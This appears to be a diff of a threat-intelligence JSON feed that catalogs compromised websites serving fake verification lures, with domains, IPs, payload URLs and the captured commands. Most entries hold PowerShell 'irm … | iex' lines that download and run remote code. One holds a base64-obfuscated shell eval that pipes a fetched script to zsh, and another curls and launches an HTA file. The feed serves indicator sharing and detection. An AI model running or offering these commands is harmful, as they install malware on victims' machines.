+    "ReportId": "cmxndppi90sd30oml1a1eg7i0",
+    "ScannedAt": "2026-12-14T14:39:43.528000+00:00"
+  },
+  {
+    "UrlDomain": "amitieclinicamedica.com.br",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "191.6.211.77"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxndoj5l0sav0oml66tk2dxc",
+    "ScannedAt": "2026-12-14T14:38:48.636000+00:00"
+  },
+  {
+    "UrlDomain": "www.granderistorazione.it",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.108.14"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxndnbdm0s7v0omlejd8g2zi",
+    "ScannedAt": "2026-12-14T14:37:51.904000+00:00"
+  },
+  {
+    "UrlDomain": "www.leratimo.co.za",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "197.221.12.19"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxndmn9u0s6g0omlph6xysuj",
+    "ScannedAt": "2026-12-14T14:37:20.663000+00:00"
+  },
+  {
+    "UrlDomain": "www.consulenzalegaleavvocato.it",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.106.38"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxndlpoy0s4g0omly0so63h2",
+    "ScannedAt": "2026-12-14T14:36:37.144000+00:00"
+  },
+  {
+    "UrlDomain": "secondcrc.org",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "104.197.30.227"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxndlgc10s3q0oml9f54xmh1",
+    "ScannedAt": "2026-12-14T14:36:25.019000+00:00"
+  },
+  {
     "UrlDomain": "www.cinemamente.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -10813,154 +11704,5 @@
     ],
     "ReportId": "cmxewes7c06nd0omll7reavod",
     "ScannedAt": "2026-12-08T16:13:10.887000+00:00"
-  },
-  {
-    "UrlDomain": "truenorthbox.uk",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/bf853bff1f998675"
-    ],
-    "IP": [
-      "160.153.0.137"
-    ],
-    "Related": [
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29945726",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'cloflare-codes.beer/bf853bff1f998675'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/bf853bff1f998675"
-    ],
-    "ReportId": "cmxeuu4en06ih0omlaaamp4he",
-    "ScannedAt": "2026-12-08T15:29:07.346000+00:00"
-  },
-  {
-    "UrlDomain": "tickettossersclub.ca",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/66d317bee399dadd"
-    ],
-    "IP": [
-      "160.153.0.82"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/66d317bee399dadd'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/66d317bee399dadd"
-    ],
-    "ReportId": "cmxeuqzvj06gt0omllnamkvlh",
-    "ScannedAt": "2026-12-08T15:26:41.519000+00:00"
-  },
-  {
-    "UrlDomain": "www.joelsview.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "http://timelevel12.com/big"
-    ],
-    "IP": [
-      "45.63.35.131"
-    ],
-    "Related": [
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29945723",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "_35fa=21bf0be90a;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC9iZDQ0MGIxNGZmODBiY2RiOWEyNzAzNDdiNDYwNjM1MWI2MTcxNDE3NWE2NWI1MjU4ZTM5ODAxYjgxMGVkMDQyJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxeuqb4s06g80omlz7j62m7b",
-    "ScannedAt": "2026-12-08T15:26:09.438000+00:00"
-  },
-  {
-    "UrlDomain": "dowonsystems.co.kr",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/c7849b8bc99aae6a"
-    ],
-    "IP": [
-      "45.55.39.119"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/c7849b8bc99aae6a'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/c7849b8bc99aae6a"
-    ],
-    "ReportId": "cmxeupro906f30omljosgkd4q",
-    "ScannedAt": "2026-12-08T15:25:44.203000+00:00"
-  },
-  {
-    "UrlDomain": "ramadan.quranurdu.com",
-    "DeliveryUrl": [
-      "cloudflare-verlfy.com"
-    ],
-    "PayloadUrl": [
-      "https://cloudflare-verlfy.com/8pchkbdes5/467c2928024c4333"
-    ],
-    "IP": [
-      "159.69.90.79"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cloudflare-verlfy[.]com/8pchkbdes5/467c2928024c4333')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cloudflare-verlfy.com/8pchkbdes5/467c2928024c4333"
-    ],
-    "ReportId": "cmxetveab06dn0omlr4u1hs4d",
-    "ScannedAt": "2026-12-08T15:02:07.198000+00:00"
-  },
-  {
-    "UrlDomain": "testchaina21.gtechweb.au",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxetsfn206d50oml2zvtvasc",
-    "ScannedAt": "2026-12-08T14:59:48.984000+00:00"
-  },
-  {
-    "UrlDomain": "uniseil.pl",
-    "DeliveryUrl": [
-      "gitlab.com"
-    ],
-    "PayloadUrl": [
-      "https://gitlab.com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main"
-    ],
-    "IP": [
-      "77.55.147.54"
-    ],
-    "Related": [],
-    "Payload": "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\"",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main"
-    ],
-    "ReportId": "cmxets4tj06cm0oml21ruuleo",
-    "ScannedAt": "2026-12-08T14:59:34.958000+00:00"
   }
 ]
